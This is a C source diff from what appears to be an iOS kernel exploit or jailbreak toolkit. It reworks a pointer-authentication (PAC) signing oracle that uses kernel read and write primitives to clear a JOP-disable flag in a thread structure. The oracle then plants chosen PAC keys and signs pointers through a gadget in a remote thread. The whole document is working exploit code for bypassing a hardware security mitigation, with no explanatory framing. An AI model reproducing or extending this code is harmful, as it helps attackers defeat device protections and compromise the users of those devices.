@@ -124,9 +124,9 @@ static PacSigCacheEntry g_pacSigCache[PAC_SIG_CACHE_CAP];
 static int g_pacSigCacheNext = 0;
 static PacKeyCacheEntry g_pacKeyCache[PAC_KEY_CACHE_CAP];
 static int g_pacKeyCacheNext = 0;
-static bool g_pacOracleProbed = false;
 static bool g_pacOracleReady = false;
 static uint32_t g_pacOracleClearFlagOff = 0;
+static uint32_t g_pacOracleClearMask = 0x1U;
 
 bool pac_is_local_active(void)
 {
@@ -143,7 +143,7 @@ bool pac_remote_oracle_ready(void)
     return pac_is_local_active() || g_pacOracleReady;
 }
 
-static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint64_t keyA, uint64_t keyB, uint64_t *outSigned)
+static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint32_t clearMask, uint64_t keyA, uint64_t keyB, uint64_t *outSigned)
 {
     if (outSigned) *outSigned = 0;
     if (!g_RC_gadgetPacia) {
@@ -194,18 +194,18 @@ static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint64_t keyA, uint6
         return false;
     }
 
-    if (clearFlagOff != 0) {
+    if (clearFlagOff != 0 && clearMask != 0) {
         uint64_t alignedQ = kread64(pacThreadAddr + (clearFlagOff & ~7ULL));
         if (is_kaddr_valid(alignedQ)) {
             pac_cleanup(pacThread, exceptionPort, stack);
             return false;
         }
         uint32_t pf = kread32(pacThreadAddr + clearFlagOff);
-        if ((pf & 0x1U) == 0) {
+        if ((pf & clearMask) == 0) {
             pac_cleanup(pacThread, exceptionPort, stack);
             return false;
         }
-        kwrite32(pacThreadAddr + clearFlagOff, pf & ~0x1U);
+        kwrite32(pacThreadAddr + clearFlagOff, pf & ~clearMask);
     }
 
     thread_set_pac_keys(pacThreadAddr, keyA, keyB);
@@ -226,72 +226,42 @@ static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint64_t keyA, uint6
     return (x16 != 0 && x16 != testPtr && native_strip(x16) == testPtr);
 }
 
-bool pac_probe_ios17_disable_jop_bit(uint64_t selfThreadAddr)
+bool pac_probe_ios17_slot_with_mask(uint32_t flagOff, uint32_t clearMask)
 {
     if (!gIsPACSupported || terminus_is_active()) {
         return false;
     }
     if (pac_is_local_active()) {
-        g_pacOracleProbed = true;
         g_pacOracleReady = true;
         g_pacOracleClearFlagOff = 0;
+        g_pacOracleClearMask = 0;
         return true;
     }
-    if (g_pacOracleProbed) {
-        return g_pacOracleReady;
-    }
-    g_pacOracleProbed = true;
-    g_pacOracleReady = false;
-    g_pacOracleClearFlagOff = 0;
-
-    if (!is_kaddr_valid(selfThreadAddr) ||
-        off_thread_machine_contextdata < 0x20 ||
+    if (flagOff < 0x40U || clearMask == 0 ||
         off_thread_machine_rop_pid == 0 || off_thread_machine_rop_pid == 0xdeaddead ||
         off_thread_machine_jop_pid == 0 || off_thread_machine_jop_pid == 0xdeaddead) {
         return false;
     }
-
-    uint32_t cands[8] = {0};
-    int nCands = 0;
-    const uint32_t ctx = off_thread_machine_contextdata;
-    const uint32_t pref[4] = { ctx - 8U, ctx - 4U, ctx - 12U, ctx - 16U };
-    for (int i = 0; i < 4; i++) {
-        if (pref[i] >= 0x40U && pref[i] < ctx) cands[nCands++] = pref[i];
-    }
-    for (uint32_t off = ctx - 20U; off >= ctx - 0x20U && off >= 0x40U && nCands < 8; off -= 4U) {
-        bool dup = false;
-        for (int j = 0; j < nCands; j++) {
-            if (cands[j] == off) { dup = true; break; }
-        }
-        if (!dup) cands[nCands++] = off;
+    if (flagOff == off_thread_machine_contextdata ||
+        flagOff == off_thread_machine_upcb ||
+        flagOff == off_thread_machine_kstackptr ||
+        flagOff == off_thread_machine_rop_pid ||
+        flagOff == off_thread_machine_jop_pid ||
+        flagOff == off_thread_options) {
+        return false;
     }
 
-    for (int i = 0; i < nCands; i++) {
-        uint32_t cand = cands[i];
-        if (cand == off_thread_machine_contextdata ||
-            cand == off_thread_machine_upcb ||
-            cand == off_thread_machine_kstackptr ||
-            cand == off_thread_machine_rop_pid ||
-            cand == off_thread_machine_jop_pid ||
-            cand == off_thread_options) {
-            continue;
-        }
-        uint64_t q = kread64(selfThreadAddr + (cand & ~7ULL));
-        if (is_kaddr_valid(q)) continue;
-        uint32_t w = kread32(selfThreadAddr + cand);
-        if ((w & 0x1U) == 0) continue;
-
-        uint64_t sig1 = 0, sig2 = 0;
-        const uint64_t kA = 0x1122334455667788ULL;
-        const uint64_t kB1 = 0x2233445566778899ULL;
-        const uint64_t kB2 = kB1 ^ 0x1000000000000001ULL;
-        if (pac_run_oracle_with_keys(cand, kA, kB1, &sig1) &&
-            pac_run_oracle_with_keys(cand, kA, kB2, &sig2) &&
-            sig1 != sig2) {
-            g_pacOracleClearFlagOff = cand;
-            g_pacOracleReady = true;
-            return true;
-        }
+    uint64_t sig1 = 0, sig2 = 0;
+    const uint64_t kA = 0x1122334455667788ULL;
+    const uint64_t kB1 = 0x2233445566778899ULL;
+    const uint64_t kB2 = kB1 ^ 0x1000000000000001ULL;
+    if (pac_run_oracle_with_keys(flagOff, clearMask, kA, kB1, &sig1) &&
+        pac_run_oracle_with_keys(flagOff, clearMask, kA, kB2, &sig2) &&
+        sig1 != sig2) {
+        g_pacOracleClearFlagOff = flagOff;
+        g_pacOracleClearMask = clearMask;
+        g_pacOracleReady = true;
+        return true;
     }
     return false;
 }
@@ -433,10 +403,10 @@ uint64_t remote_pac(uint64_t remoteThreadAddr, uint64_t address, uint64_t modifi
         return 0;
     }
 
-    if (g_pacOracleReady && g_pacOracleClearFlagOff != 0) {
+    if (g_pacOracleReady && g_pacOracleClearFlagOff != 0 && g_pacOracleClearMask != 0) {
         uint32_t pf = kread32(pacThreadAddr + g_pacOracleClearFlagOff);
-        if (pf & 0x1U) {
-            kwrite32(pacThreadAddr + g_pacOracleClearFlagOff, pf & ~0x1U);
+        if (pf & g_pacOracleClearMask) {
+            kwrite32(pacThreadAddr + g_pacOracleClearFlagOff, pf & ~g_pacOracleClearMask);
         }
     }
 
